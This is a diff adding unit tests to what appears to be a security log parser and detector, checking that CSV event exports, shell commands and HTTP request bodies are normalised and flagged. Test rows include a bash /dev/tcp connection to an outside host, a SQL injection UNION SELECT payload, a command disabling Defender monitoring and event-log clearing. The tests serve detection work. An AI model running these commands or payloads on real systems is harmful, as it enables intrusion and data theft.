@@ -141,5 +141,70 @@ class Forms(unittest.TestCase):
         self.assertEqual({r["n"].get("host") for r in out}, {"pc1.example.org"})
 
 
+def table(head, *lines):
+    text = io.StringIO()
+    csv.writer(text).writerows([head.split(","), *lines])
+    return read(text.getvalue())
+
+
+class TablesWithTheirOwnNames(unittest.TestCase):
+    """Windows events, file shares, USB drives and typed commands as somebody saved them to a CSV."""
+
+    def test_evtxecmd_keeps_its_columns(self):
+        head = ("RecordNumber,EventRecordId,TimeCreated,EventId,Level,Provider,Channel,ProcessId,ThreadId,Computer,ChunkNumber,UserId,MapDescription,UserName,RemoteHost,PayloadData1,"
+                "PayloadData2,PayloadData3,PayloadData4,PayloadData5,PayloadData6,ExecutableInfo,HiddenRecord,SourceFile,Keywords,ExtraDataOffset,Payload")
+
+        def line(n, eid, what, provider, payload):
+            return [n, n, f"2026-12-20 10:00:{n:02d}.1234567", eid, "Info", provider, "Security", 1120, 4788, "PC-14", 0, "", what, "CORP\\dana", "", "SID: S-1-5-21-1-2-3-1001",
+                    "Domain: CORP", "LogonID: 0x3CF3F", "Count: 1", "ActivityID: ad0e55ef", "", "", "False", "C:\\export\\Security.evtx", "0x40", 0, json.dumps(payload)]
+        read_key = {"EventData": {"Data": [{"@Name": "SubjectUserName", "#text": "dana"}, {"@Name": "TargetName", "#text": "app"}]}}
+        out = table("\ufeff" + head, line(1, 1102, "Event log cleared", "Microsoft-Windows-Eventlog", {"UserData": {"LogFileCleared": {"SubjectUserName": "dana"}}}),
+                    *[line(n, 5379, "Credential Manager credentials were read", "Microsoft-Windows-Security-Auditing", read_key) for n in range(2, 12)])
+        self.assertEqual((str(out[0]["raw"].get("EventID")), out[0]["n"]["host"], len(out)), ("1102", "PC-14", 11))
+        self.assertIn("Security Eventlog Cleared", rules(out))
+        self.assertEqual(sum(bool(r["n"].get("detected_by")) for r in out), 1)
+
+    def test_events_with_their_number_and_other_column_names(self):
+        ps = "timestamp,event_id,event_name,user,host,script_block"
+        out = table(ps, ["2026-12-20 10:00:00", 4104, "ScriptBlockLogging", "dana", "PC-14", "Set-MpPreference -DisableRealtimeMonitoring $true"],
+                    ["2026-12-20 10:01:00", 4104, "ScriptBlockLogging", "dana", "PC-14", "Get-ChildItem -Path C:\\Users"])
+        self.assertEqual([r["n"].get("severity") for r in out], ["high", None])
+        out = table("timestamp,event_id,event_name,user,workstation,service_name,service_binary,member_added,group",
+                    ["2026-12-20 10:00:00", 7045, "NewServiceInstalled", "dana", "PC-14", "Updater", "C:\\Windows\\Temp\\upd.exe", "", ""],
+                    ["2026-12-20 10:01:00", 4732, "UserAddedToLocalGroup", "dana", "PC-14", "", "", "guest7", "Administrators"])
+        self.assertEqual((out[0]["raw"].get("ImagePath"), out[1]["raw"].get("TargetUserName"), out[1]["raw"].get("MemberName")), ("C:\\Windows\\Temp\\upd.exe", "Administrators", "guest7"))
+
+    def test_a_usb_drive_is_no_machine(self):
+        out = table("timestamp,user,workstation,event,device_type,device_name,drive_letter", ["2026-12-20 10:00:00", "dana", "PC-14", "DeviceConnected", "USB Mass Storage", "Flash 64GB", "E:"],
+                    ["2026-12-20 10:01:00", "dana", "PC-14", "DeviceConnected", "USB Keyboard", "Office Keyboard", ""])
+        self.assertEqual({r["n"].get("host") for r in out}, {"PC-14"})
+
+    def test_a_typed_command_without_its_program(self):
+        head = "timestamp,ip,event_type,message,command"
+        out = table(head, ["2026-12-20 10:00:00", "203.0.113.9", "exec_command", "Entered command", 'nohup bash -c "exec 6<>/dev/tcp/198.51.100.7/443 && cat 0<&6 > /tmp/a"'],
+                    ["2026-12-20 10:01:00", "203.0.113.9", "exec_command", "Entered command", "ls"], ["2026-12-20 10:02:00", "203.0.113.9", "SSH disconnect", "closed", "exit"])
+        self.assertEqual([bool(r["n"].get("detected_by")) for r in out], [True, False, False])
+
+
+class BodyOfARequest(unittest.TestCase):
+    @staticmethod
+    def post(body, path="/index.php", status=200):
+        return {"client_ip": "203.0.113.9", "method": "POST", "uri": path, "status": status, "user_agent": "Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0", "request_body": body, "time": "2026-12-20T10:00:00+00:00"}
+
+    def test_an_attack_in_a_form(self):
+        out = rows(self.post("name=x&id=1%27+UNION+SELECT+user,pass+FROM+users--+-"), self.post("name=Dana&text=The+union+will+select+a+speaker"),
+                   self.post("text=Please+drop+the+table+at+the+door%3B+I+will+update+the+set+list"), self.post("comment=How+do+I+use+%3Cb%3Ebold%3C%2Fb%3E+text%3F"))
+        self.assertEqual([bool(r["n"].get("detected_by")) for r in out], [True, False, False, False])
+
+    def test_a_password_is_not_kept(self):
+        out = rows(*[self.post("user=dana&password=Winter-Garden-77&x=1", "/login") for _ in range(2)])
+        self.assertNotIn("Winter-Garden-77", json.dumps([{k: v for k, v in r["raw"].items() if k.startswith("intact.")} for r in out]))
+
+    def test_words_of_sshd_in_a_column(self):
+        lines = [[f"2026-12-20 10:00:{i:02d}", "invalid_user", f"name{i}", "203.0.113.9", "web01"] for i in range(40)]
+        out = table("timestamp,event,username,src_ip,host", *lines)
+        self.assertTrue(any("behaviour" in str(r["n"].get("detected_by")) for r in out))
+
+
 if __name__ == "__main__":
     unittest.main()
